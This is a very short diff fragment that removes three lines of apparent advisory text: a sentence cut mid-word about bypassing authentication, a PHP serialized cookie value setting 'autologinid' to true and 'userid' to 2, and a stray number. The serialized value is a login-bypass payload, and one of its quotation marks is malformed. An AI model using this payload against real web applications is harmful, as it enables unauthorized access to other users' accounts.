@@ -1,3 +1,0 @@
-ssible to bypass the authentication control:
-a:2:{s:11:"autologinid”;b:1;s:6:"userid";s:1:"2";}
-72
